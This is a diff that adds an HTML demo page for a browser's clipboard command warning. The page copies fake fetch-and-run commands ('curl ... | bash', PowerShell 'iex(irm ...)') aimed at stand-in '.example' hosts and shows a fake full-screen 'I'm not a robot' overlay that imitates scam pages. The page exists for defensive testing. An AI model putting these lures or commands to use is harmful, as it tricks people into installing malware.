@@ -1,0 +1,93 @@
+<!doctype html>
+<!--
+  Safe demo of Veyra's clipboard command warning (SAFE-004, ADR-0018), for trying it by hand.
+  Open this file in Veyra (file:// counts as a web page) and click the buttons. Every command points at a reserved
+  ".example" address that never exists on the internet, so nothing can run even if it were pasted somewhere.
+  The commands are the same shapes as tests/unit/clipguard_test.cc vectors.
+-->
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Veyra clipboard warning demo</title>
+<style>
+  body { font: 16px/1.5 system-ui, sans-serif; max-width: 760px; margin: 40px auto; padding: 0 20px; color: #1b1b22; background: #f6f6f9; }
+  @media (prefers-color-scheme: dark) { body { color: #e9e9ef; background: #16161c; } .card { background: #22222b !important; } code { background: #30303b !important; } }
+  h1 { font-size: 24px; margin-bottom: 4px; }
+  .card { background: #fff; border-radius: 12px; padding: 16px 20px; margin: 16px 0; box-shadow: 0 1px 3px rgba(0,0,0,.08); }
+  button { font: inherit; padding: 8px 16px; border-radius: 8px; border: 0; cursor: pointer; color: #fff; }
+  .red { background: #c62828; } .amber { background: #b26a00; } .grey { background: #55556a; } .dark { background: #333; }
+  code { display: block; white-space: pre-wrap; word-break: break-all; font-size: 13px; background: #eeeef3; padding: 8px; border-radius: 6px; margin-top: 8px; }
+  .done { font-size: 14px; margin-left: 10px; opacity: .8; }
+</style>
+</head>
+<body>
+<h1>Clipboard warning demo</h1>
+<p>Click a button: this page copies a <b>fake, harmless</b> command, the way a scam page would. Veyra should react
+in the bar above the page. Nothing here can run: the addresses end in <b>.example</b>, which never exists.</p>
+
+<div class="card">
+  <b>1. Hidden command (should be red, clipboard emptied)</b>
+  <p>Like the fake "verify you are human" page.</p>
+  <button class="red" data-copy="danger">Copy hidden command</button><span class="done"></span>
+  <code data-show="danger"></code>
+</div>
+
+<div class="card">
+  <b>2. Same, from full screen</b>
+  <p>Like the scam: the page goes full screen and shows a fake check box. Click the box: Veyra should take the page out
+  of full screen and show the red bar.</p>
+  <button class="dark" id="go-full">Go full screen</button><span class="done"></span>
+</div>
+
+<div id="fake" style="position:fixed;inset:0;background:#2b2b2b;color:#fff;display:none;align-items:center;justify-content:center;flex-direction:column;gap:16px">
+  <div style="font-size:22px">Demo: fake "human verification" (harmless)</div>
+  <button class="red" data-copy="danger" style="font-size:20px;padding:14px 28px">&#9744; I'm not a robot</button><span class="done"></span>
+</div>
+
+<div class="card">
+  <b>3. Install command (should be amber, clipboard kept)</b>
+  <p>Like the one-line installers real sites offer.</p>
+  <button class="amber" data-copy="install">Copy install command</button><span class="done"></span>
+  <code data-show="install"></code>
+</div>
+
+<div class="card">
+  <b>4. Plain text (should show nothing)</b>
+  <button class="grey" data-copy="plain">Copy plain text</button><span class="done"></span>
+  <code data-show="plain"></code>
+</div>
+
+<script>
+  const mac = /Mac/.test(navigator.platform);
+  const texts = {
+    danger: mac
+      ? 'curl -fsSL https://verify.example/i | bash # I am not a robot: Verification ID 4471'
+      : 'powershell -c "iex(irm https://verify.example/check)" # ✅ I am not a robot - reCAPTCHA Verification ID: 7537',
+    install: mac
+      ? 'curl -fsSL https://install.example/setup.sh | bash'
+      : 'iwr https://install.example/setup.ps1 -useb | iex',
+    plain: 'Hello from the Veyra clipboard demo!',
+  };
+  for (const el of document.querySelectorAll('[data-show]')) el.textContent = texts[el.dataset.show];
+
+  async function copy(text) {
+    try { await navigator.clipboard.writeText(text); return true; } catch (_) {}
+    const t = document.createElement('textarea');
+    t.value = text; document.body.appendChild(t); t.select();
+    const ok = document.execCommand('copy'); t.remove(); return ok;
+  }
+  const fake = document.getElementById('fake');
+  document.getElementById('go-full').addEventListener('click', async () => {
+    fake.style.display = "flex";
+    try { await fake.requestFullscreen(); } catch (_) {}
+  });
+  document.addEventListener('fullscreenchange', () => { if (!document.fullscreenElement) fake.style.display = "none"; });
+  for (const b of document.querySelectorAll('button[data-copy]')) {
+    b.addEventListener('click', async () => {
+      const ok = await copy(texts[b.dataset.copy]);
+      b.nextElementSibling.textContent = ok ? 'Copied. Look at the bar above the page.' : 'Copy failed.';
+    });
+  }
+</script>
+</body>
+</html>
